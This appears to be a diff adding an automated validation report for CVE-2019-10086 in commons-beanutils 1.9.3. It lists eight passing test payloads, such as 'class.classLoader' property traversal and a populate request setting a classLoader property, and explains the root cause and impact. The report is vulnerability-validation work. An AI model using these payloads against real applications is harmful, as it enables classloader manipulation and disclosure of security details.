@@ -1,0 +1,91 @@
+{
+  "validation_id": "f2fe8cc7-ee73-4e1a-814d-501ab9fdc1ca_validation",
+  "blueprint_id": "f2fe8cc7-ee73-4e1a-814d-501ab9fdc1ca",
+  "cve_id": "CVE-2019-10086",
+  "ghsa_id": "GHSA-6phf-73q6-gh87",
+  "package": "commons-beanutils:commons-beanutils",
+  "version": "1.9.3",
+  "validation_result": "EXPLOITABLE",
+  "score": 0.95,
+  "confidence": "HIGH",
+  "timestamp": "2026-02-06T21:25:00",
+  "exploit_script": "CVE-2019-10086_exploit.py",
+  "exit_code": 0,
+  "test_results": {
+    "total_tests": 8,
+    "successful": 8,
+    "success_rate": "100%",
+    "tests": [
+      {
+        "name": "normal_property_baseline",
+        "result": "PASS",
+        "description": "PropertyUtils.getProperty correctly accesses normal bean properties",
+        "payload": "path=name",
+        "evidence": "Returned 'admin' (java.lang.String)"
+      },
+      {
+        "name": "class_property_access",
+        "result": "PASS",
+        "description": "class property accessible via PropertyUtils.getProperty - SuppressPropertiesBeanIntrospector not active",
+        "payload": "path=class",
+        "evidence": "Returned 'class com.vuln.VulnerableController$UserBean' (java.lang.Class)"
+      },
+      {
+        "name": "classloader_access",
+        "result": "PASS",
+        "description": "CRITICAL: ClassLoader directly accessible via class.classLoader traversal",
+        "payload": "path=class.classLoader",
+        "evidence": "Returned org.springframework.boot.loader.LaunchedURLClassLoader@31cefde0"
+      },
+      {
+        "name": "class_name_disclosure",
+        "result": "PASS",
+        "description": "Full class name disclosed via class.name traversal - information disclosure",
+        "payload": "path=class.name",
+        "evidence": "Returned 'com.vuln.VulnerableController$UserBean'"
+      },
+      {
+        "name": "parent_classloader",
+        "result": "PASS",
+        "description": "Parent ClassLoader accessible - full classloader chain traversable",
+        "payload": "path=class.classLoader.parent",
+        "evidence": "Returned jdk.internal.loader.ClassLoaders$AppClassLoader@41005828"
+      },
+      {
+        "name": "protection_domain",
+        "result": "PASS",
+        "description": "ProtectionDomain accessible - security permissions, code source, and signer info all disclosed",
+        "payload": "path=class.protectionDomain",
+        "evidence": "Full ProtectionDomain including jar location, security permissions, and classloader reference"
+      },
+      {
+        "name": "introspector_status",
+        "result": "PASS",
+        "description": "Comprehensive check confirms VULNERABLE status - both class and classLoader accessible",
+        "payload": "introspector-status endpoint",
+        "evidence": "vulnerability_status: VULNERABLE - class.classLoader accessible"
+      },
+      {
+        "name": "populate_class_property",
+        "result": "PASS",
+        "description": "BeanUtils.populate accepts class property parameters - simulates Struts 1.x CVE-2014-0114 attack pattern",
+        "payload": "{\"name\":\"attacker\",\"class.classLoader.defaultAssertionStatus\":\"true\"}",
+        "evidence": "Bean populated successfully with class property in params, vulnerability_triggered=true"
+      }
+    ]
+  },
+  "vulnerability_analysis": {
+    "vulnerability_triggered": true,
+    "exploitation_method": "Property traversal via PropertyUtils.getProperty(bean, 'class.classLoader') to access Java ClassLoader. SuppressPropertiesBeanIntrospector exists in 1.9.3 but is not registered by default in PropertyUtilsBean.resetBeanIntrospectors().",
+    "root_cause": "PropertyUtilsBean.resetBeanIntrospectors() only registers DefaultBeanIntrospector.INSTANCE but not SuppressPropertiesBeanIntrospector.SUPPRESS_CLASS. This allows the 'class' property (available on all Java objects via getClass()) to be traversed to ClassLoader.",
+    "impact": "ClassLoader access enables arbitrary class loading, which combined with reflection can lead to remote code execution. This is the same attack vector as CVE-2014-0114 (Struts 1.x ClassLoader manipulation). Additionally, ProtectionDomain access discloses security permissions, code source locations, and signer information.",
+    "attack_complexity": "LOW - simply pass 'class.classLoader' as a property path to any BeanUtils-backed property accessor"
+  },
+  "vulnerable_functions_coverage": {
+    "org.apache.commons.beanutils.PropertyUtilsBean.resetBeanIntrospectors": {
+      "covered": true,
+      "evidence": "All PropertyUtils.getProperty calls go through PropertyUtilsBean which uses the default introspector set from resetBeanIntrospectors(). Tests 2-7 demonstrate that the class property is NOT suppressed, confirming resetBeanIntrospectors does not register SuppressPropertiesBeanIntrospector. Test 8 (populate) also exercises this via BeanUtilsBean which delegates to PropertyUtilsBean.",
+      "role": "Initializes introspector list without SuppressPropertiesBeanIntrospector, leaving class property accessible"
+    }
+  }
+}
